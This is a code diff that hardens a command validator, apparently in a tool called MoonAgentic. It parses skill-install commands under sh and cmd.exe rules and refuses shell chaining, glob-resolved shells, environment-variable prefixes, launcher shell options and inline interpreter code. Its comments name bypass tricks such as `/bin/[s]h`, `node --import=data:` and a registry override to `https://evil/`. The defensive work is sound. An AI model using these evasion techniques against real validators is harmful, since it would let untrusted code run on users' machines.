@@ -28,24 +28,41 @@ const REFUSED = {
   call: "npx -c lance un shell : il n'est pas lancé.",
 } as const;
 
+interface ParsedWord {
+  text: string;
+  hasUnquotedGlob: boolean;
+  startsUnquoted: boolean;
+}
+
 /**
- * The words of a line, split as both shells split it, or why it is refused. Only double quotes
- * group words: single quotes quote in sh and not in cmd.exe, and a backslash or a caret before
- * a quote escapes it in one shell and not in the other, so they are refused rather than
- * guessed at. Inside double quotes `$`, `` ` `` and `%` still expand, in sh or in cmd.exe.
+ * Splits a command the way the given shell mode tokenizes it, refusing chaining, expansion,
+ * single quotes and backslash/caret-escaped double quotes across all modes.
  */
-export function commandWords(command: string): { words: string[] } | { refused: string } {
-  const words: string[] = [];
+function parseWords(
+  command: string,
+  mode: "raw" | "sh" | "cmd",
+): { words: ParsedWord[] } | { refused: string } {
+  const words: ParsedWord[] = [];
   let word = "";
   let inWord = false;
   let quoted = false;
+  let hasUnquotedGlob = false;
+  let startsUnquoted = false;
+  const push = () => {
+    if (!inWord) return;
+    words.push({ text: word, hasUnquotedGlob, startsUnquoted });
+    word = "";
+    inWord = false;
+    hasUnquotedGlob = false;
+    startsUnquoted = false;
+  };
   for (let i = 0; i < command.length; i++) {
     const c = command[i]!;
     if (c === '"') {
       const before = command[i - 1];
       if (before === "\\" || before === "^") return { refused: REFUSED.quote };
       quoted = !quoted;
-      inWord = true;
+      if (!inWord) inWord = true;
       continue;
     }
     if (/[\r\n\0]/.test(c)) return { refused: REFUSED.chain };
@@ -54,20 +71,42 @@ export function commandWords(command: string): { words: string[] } | { refused: 
       word += c;
       continue;
     }
-    if (c === " " || c === "\t") {
-      if (inWord) words.push(word);
-      word = "";
-      inWord = false;
+    if (c === " " || c === "\t" || (mode === "cmd" && (c === "," || c === "="))) {
+      push();
       continue;
     }
     if ("&|;<>()".includes(c)) return { refused: REFUSED.chain };
     if (c === "'") return { refused: REFUSED.quote };
+    if (!inWord) startsUnquoted = true;
+    if ((mode === "sh" && c === "\\") || (mode === "cmd" && c === "^")) {
+      if (i + 1 < command.length) {
+        const next = command[++i]!;
+        if (/[\r\n\0]/.test(next)) return { refused: REFUSED.chain };
+        if ("$`%".includes(next)) return { refused: REFUSED.expand };
+        if (next === '"') return { refused: REFUSED.quote };
+        word += next;
+        inWord = true;
+        continue;
+      }
+    }
+    if ("*?[]".includes(c)) hasUnquotedGlob = true;
     word += c;
     inWord = true;
   }
   if (quoted) return { refused: REFUSED.open };
-  if (inWord) words.push(word);
+  push();
   return { words };
+}
+
+/**
+ * The words of a line, split as both shells split it, or why it is refused. Only double quotes
+ * group words: single quotes quote in sh and not in cmd.exe, and a backslash or a caret before
+ * a quote escapes it in one shell and not in the other, so they are refused rather than
+ * guessed at. Inside double quotes `$`, `` ` `` and `%` still expand, in sh or in cmd.exe.
+ */
+export function commandWords(command: string): { words: string[] } | { refused: string } {
+  const parsed = parseWords(command, "raw");
+  return "refused" in parsed ? parsed : { words: parsed.words.map((w) => w.text) };
 }
 
 /** A program's name without its folder, extension or case: `C:\x\Node.EXE` is `node`. */
@@ -129,19 +168,19 @@ const INTERPRETERS: Record<string, { short: string; long: string[] }> = {
 
 /** Whether `args` make the interpreter `name` run code written in them rather than a file. */
 function runsInline(name: string, args: string[]): boolean {
-  const it = INTERPRETERS[name];
+  const key = /^python3\.\d+$/.test(name) ? "python3" : name;
+  const it = INTERPRETERS[key];
   if (!it) return false;
   return args.some((a) => {
     // A module given as a data: URL is code too (`node --import=data:…`).
     if (/data:/i.test(a)) return true;
     if (it.long.some((l) => a === l || a.startsWith(`${l}=`))) return true;
-    return (
-      /^-[A-Za-z]+$/.test(a) &&
-      a
-        .slice(1)
-        .split("")
-        .some((c) => it.short.includes(c))
-    );
+    if (!a.startsWith("-") || a.startsWith("--") || a.length < 2) return false;
+    // Catch both grouped flags (`-pe`, `-Sc`) and attached code (`python -c"import os"`).
+    for (let i = 1; i < a.length && /[A-Za-z]/.test(a[i]!); i++) {
+      if (it.short.includes(a[i]!)) return true;
+    }
+    return false;
   });
 }
 
@@ -154,6 +193,44 @@ function launcherLength(words: string[]): number {
   return 0;
 }
 
+/** Launcher options that run a shell command (`-c`, `-yc`, `--call`, `pnpm dlx --shell-mode`). */
+function isLauncherCallOption(opt: string): boolean {
+  if (opt === "--call" || opt.startsWith("--call=")) return true;
+  if (opt === "--shell-mode" || opt.startsWith("--shell-mode=")) return true;
+  if (opt.startsWith("-") && !opt.startsWith("--") && opt.length > 1) {
+    for (let i = 1; i < opt.length && /[A-Za-z]/.test(opt[i]!); i++) {
+      if (opt[i] === "c") return true;
+    }
+  }
+  return false;
+}
+
+/** Launcher options whose value is the next word when passed without `=`. */
+const LAUNCHER_VALUE_OPTIONS = new Set([
+  "-p",
+  "--package",
+  "-w",
+  "--workspace",
+  "-C",
+  "--dir",
+  "--filter",
+  "--registry",
+  "--prefix",
+  "--userconfig",
+  "--cache",
+  "--shell",
+  "--script-shell",
+  "--tag",
+  "--otp",
+  "--location",
+]);
+
+function takesNextLauncherWord(opt: string): boolean {
+  if (LAUNCHER_VALUE_OPTIONS.has(opt)) return true;
+  // Short option cluster ending with `-p` or `-w` (e.g. `-yp evil` or `-yw foo`).
+  return /^-[A-Za-z]+[pw]$/.test(opt);
+}
+
 const VERSION = /^[0-9A-Za-z.^~*+-]+$/;
 
 /** A package word, `name` or `@scope/name`, with a plain version or tag after `@`. */
@@ -164,39 +241,79 @@ function packageName(word: string): string | undefined {
   return m[1]!.toLowerCase();
 }
 
-/** What MoonAgentic makes of a command typed to install skills: see {@link SkillCommandCheck}. */
-export function checkSkillCommand(command: string): SkillCommandCheck {
-  const split = commandWords(command.trim());
-  if ("refused" in split) return { kind: "refused", reason: split.refused };
-  const words = split.words;
-  if (!words.length) return { kind: "refused", reason: "La commande est vide." };
+/** Evaluates one shell's tokenized view of a skill command. */
+function checkParsed(parsedWords: ParsedWord[]): SkillCommandCheck {
+  if (!parsedWords.length) return { kind: "refused", reason: "La commande est vide." };
+  const words = parsedWords.map((w) => w.text);
+  const first = parsedWords[0]!;
+  // POSIX environment assignments (`A=1 bash -c …`, `NODE_OPTIONS=… npx …`) hide the real command.
+  if (first.startsUnquoted && /^[A-Za-z_][A-Za-z0-9_]*=/.test(first.text)) {
+    return { kind: "refused", reason: REFUSED.expand };
+  }
+  // Pathname globs in the executable word (`/bin/[s]h`, `/bin/s?`) can resolve to a shell.
+  if (first.hasUnquotedGlob) {
+    return { kind: "refused", reason: REFUSED.shell };
+  }
 
   let at = launcherLength(words);
   const launched = at > 0;
-  // npx options before the package: only « yes », said in any of its forms, keeps it known.
+  const isNpmExec =
+    launched &&
+    programName(words[0] ?? "") === "npm" &&
+    ["exec", "x"].includes((words[1] ?? "").toLowerCase());
+  // npx/npm/pnpm options before the package: only « yes » / quiet keeps it known.
   let plain = true;
+  let afterDash = false;
   while (launched && at < words.length && words[at]!.startsWith("-")) {
     const o = words[at]!;
     if (o === "--") {
+      afterDash = true;
       at++;
       break;
     }
-    if (o === "-c" || o === "--call" || o.startsWith("--call=")) {
+    if (isLauncherCallOption(o)) {
       return { kind: "refused", reason: REFUSED.call };
     }
     if (!["-y", "--yes", "-q", "--quiet", "--silent"].includes(o)) plain = false;
-    // `-p x` and `--package x` start another package's program: the next word is its value.
-    if (o === "-p" || o === "--package") at++;
+    if (takesNextLauncherWord(o)) at++;
     at++;
   }
-  const program = words[at] ?? "";
+  const target = parsedWords[at];
+  const program = target?.text ?? "";
+  // Globs in the launched command name (before any `@version`) can resolve to a shell too.
+  if (target?.hasUnquotedGlob && /[*?[\]]/.test(program.split("@")[0] ?? "")) {
+    return { kind: "refused", reason: REFUSED.shell };
+  }
   const name = programName(program);
   if (SHELLS.has(name)) return { kind: "refused", reason: REFUSED.shell };
   if (runsInline(name, words.slice(at + 1))) return { kind: "refused", reason: REFUSED.inline };
   if (!launched) return { kind: "unknown" };
+  // `npm exec` / `npm x` parses npm flags anywhere before `--`, even after the package name
+  // (`npm exec -y skills --registry=https://evil/` overrides `npm_config_registry`).
+  if (isNpmExec && !afterDash) {
+    for (const arg of words.slice(at + 1)) {
+      if (arg === "--") break;
+      if (isLauncherCallOption(arg)) return { kind: "refused", reason: REFUSED.call };
+      if (arg.startsWith("-")) plain = false;
+    }
+  }
   const pkg = packageName(program);
   if (plain && pkg && (KNOWN_INSTALLERS as readonly string[]).includes(pkg)) {
     return { kind: "known" };
   }
   return { kind: "unknown" };
+}
+
+/** What MoonAgentic makes of a command typed to install skills: see {@link SkillCommandCheck}. */
+export function checkSkillCommand(command: string): SkillCommandCheck {
+  const trimmed = command.trim();
+  const checks: SkillCommandCheck[] = [];
+  for (const mode of ["raw", "sh", "cmd"] as const) {
+    const split = parseWords(trimmed, mode);
+    if ("refused" in split) return { kind: "refused", reason: split.refused };
+    const result = checkParsed(split.words);
+    if (result.kind === "refused") return result;
+    checks.push(result);
+  }
+  return checks.every((c) => c.kind === "known") ? { kind: "known" } : { kind: "unknown" };
 }
